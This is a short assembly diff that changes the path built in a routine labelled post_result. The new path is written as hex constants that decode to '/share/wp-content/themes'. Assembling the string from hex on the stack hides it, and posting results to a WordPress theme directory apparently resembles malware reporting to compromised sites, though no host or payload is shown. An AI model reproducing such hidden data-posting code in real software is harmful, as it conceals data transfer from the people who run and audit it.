@@ -193,11 +193,15 @@ post_result:
     mov byte ptr [rbp - 508], 0
     lea rdx, [rbp - 512]
 
-    mov rax, 0x73746c757365722f
+    mov rax, 0x772f65726168732f
+    mov [rbp - 544], rax
+    mov rax, 0x6e65746e6f632d70
+    mov [rbp - 536], rax
+    mov rax, 0x73656d6568742f74
     mov [rbp - 528], rax
     xor eax, eax
     mov [rbp - 520], rax
-    lea r8, [rbp - 528]
+    lea r8, [rbp - 544]
 
     mov rcx, r15
     xor r9, r9
